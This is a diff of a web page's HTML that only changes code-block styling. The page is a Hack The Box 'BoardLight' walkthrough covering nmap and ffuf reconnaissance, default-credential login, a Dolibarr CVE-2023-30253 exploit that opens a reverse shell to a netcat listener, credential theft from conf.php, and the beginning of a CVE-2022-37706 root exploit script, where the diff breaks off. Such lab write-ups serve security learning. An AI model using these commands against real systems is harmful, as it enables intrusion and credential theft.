@@ -147,7 +147,7 @@
 </ol>
 <h2 id="1-service-enumeration">1. Service Enumeration</h2>
 <p>As usual, we start with an Nmap scan to identify open ports and services:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/HTB/BoardLight<span style="color:#f92672">]</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/HTB/BoardLight<span style="color:#f92672">]</span>
 </span></span><span style="display:flex;"><span>└──╼ $ nmap -sV -sC -oA nmap/BoardLight 10.10.11.11
 </span></span><span style="display:flex;"><span>Starting Nmap 7.93 <span style="color:#f92672">(</span> https://nmap.org <span style="color:#f92672">)</span> at 2024-07-11 23:20 IDT
 </span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.11.11
@@ -167,12 +167,12 @@
 </span></span></code></pre></div><h2 id="2-web-recon">2. Web Recon</h2>
 <h3 id="subdomain-enumeration">Subdomain Enumeration</h3>
 <p>To identify potential subdomains, we use ffuf for fuzzing:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-20000.txt <span style="color:#ae81ff">\
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-20000.txt <span style="color:#ae81ff">\
 </span></span></span><span style="display:flex;"><span>     -u <span style="color:#e6db74">&#34;http://boardlight.htb&#34;</span> -H <span style="color:#e6db74">&#34;HOST: FUZZ.boardlight.htb&#34;</span> -c -fs <span style="color:#ae81ff">15949</span>
 </span></span></code></pre></div><p>Result: No useful subdomains found. The Host header seems ignored, and the server responds with default content.</p>
 <h3 id="discovery-of-another-domain">Discovery of Another Domain</h3>
 <p>While exploring the website, we notice a reference to another domain, <strong>board.htb</strong>. Enumeration on this domain yields a new subdomain:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-20000.txt <span style="color:#ae81ff">\
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-20000.txt <span style="color:#ae81ff">\
 </span></span></span><span style="display:flex;"><span>     -u <span style="color:#e6db74">&#34;http://board.htb&#34;</span> -H <span style="color:#e6db74">&#34;HOST: FUZZ.board.htb&#34;</span> -c -fs <span style="color:#ae81ff">15949</span>
 </span></span></code></pre></div><p>Result: Subdomain <strong>crm.board.htb</strong> is discovered, hosting Dolibarr ERP/CRM software.</p>
 <h2 id="3-exploiting-cve-2023-30253">3. Exploiting CVE-2023-30253</h2>
@@ -188,7 +188,7 @@
 <p>After some testing, the default credentials admin:admin work for login. A known vulnerability, <code>CVE-2023-30253</code>, allows remote code execution through uppercase manipulation in PHP data.</p>
 <p>Now, we can a <a href="https://github.com/nikn0laty/Exploit-for-Dolibarr-17.0.0-CVE-2023-30253">github exploit</a> to achieve RCE.</p>
 <p>Which grants us a shell as www-data.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/hackthebox/BoardLight<span style="color:#f92672">]</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/hackthebox/BoardLight<span style="color:#f92672">]</span>
 </span></span><span style="display:flex;"><span>└──╼ $ python3 exp.py http://crm.board.htb admin admin 10.10.14.14 <span style="color:#ae81ff">1234</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Trying authentication...
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>**<span style="color:#f92672">]</span> Login: admin
@@ -196,7 +196,7 @@
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Trying created site...
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Trying created page...
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Trying editing page and call reverse shell... Press Ctrl+C after successful connection
-</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/hackthebox/BoardLight<span style="color:#f92672">]</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/hackthebox/BoardLight<span style="color:#f92672">]</span>
 </span></span><span style="display:flex;"><span>└──╼ $ nc -lvp <span style="color:#ae81ff">1234</span>
 </span></span><span style="display:flex;"><span>listening on <span style="color:#f92672">[</span>any<span style="color:#f92672">]</span> <span style="color:#ae81ff">1234</span> ...
 </span></span><span style="display:flex;"><span>connect to <span style="color:#f92672">[</span>10.10.14.14<span style="color:#f92672">]</span> from board.htb <span style="color:#f92672">[</span>10.10.11.11<span style="color:#f92672">]</span> <span style="color:#ae81ff">35672</span>
@@ -205,7 +205,7 @@
 </span></span><span style="display:flex;"><span>www-data@boardlight:~/html/crm.board.htb/htdocs/public/website$
 </span></span></code></pre></div><h2 id="4-lateral-movement">4. Lateral Movement</h2>
 <p>Dolibarr&rsquo;s configuration file /conf/conf.php reveals MySQL database credentials. Using these, we access Larissa&rsquo;s account, which we can found among the web server users:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat ./crm.board.htb/htdocs/conf/conf.php
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat ./crm.board.htb/htdocs/conf/conf.php
 </span></span><span style="display:flex;"><span>&lt;?php
 </span></span><span style="display:flex;"><span>//
 </span></span><span style="display:flex;"><span>// File generated by Dolibarr installer 17.0.0 on May 13, <span style="color:#ae81ff">2024</span>
@@ -229,18 +229,18 @@
 </span></span><span style="display:flex;"><span>$dolibarr_main_db_collation<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;utf8_unicode_ci&#39;</span>;
 </span></span><span style="display:flex;"><span>// Authentication settings
 </span></span><span style="display:flex;"><span>$dolibarr_main_authentication<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;dolibarr&#39;</span>;
-</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh larissa@board.htb
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh larissa@board.htb
 </span></span></code></pre></div><h2 id="5-privilege-escalation">5. Privilege Escalation</h2>
 <p>User Larissa lacks sudo privileges, so we search for SUID binaries:</p>
 <p>We can use linpeas, or if we do it manually, we can use the following command, which will list all SUID binaries on the system:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 -exec ls -la <span style="color:#f92672">{}</span> <span style="color:#ae81ff">\;</span> 2&gt;/dev/null
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 -exec ls -la <span style="color:#f92672">{}</span> <span style="color:#ae81ff">\;</span> 2&gt;/dev/null
 </span></span></code></pre></div><p>
     <img src="/assets/img/writeupImgs/boardlight/htb_boardlight_11_perm.jpg" width="700"
     alt="Descripción">  
 </p>
 <h3 id="exploiting-cve-2022-37706-enlightenment">Exploiting CVE-2022-37706 (Enlightenment)</h3>
 <p>The target system has an outdated Enlightenment version (0.25.3) with an SUID vulnerability. This <a href="https://github.com/MaherAzzouzi/CVE-2022-37706-LPE-exploit">github script</a> exploits CVE-2022-37706 for root access:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
 </span></span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;CVE-2022-37706&#34;</span>
 </span></span><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;[*] Trying to find the vulnerable SUID file...&#34;</span>
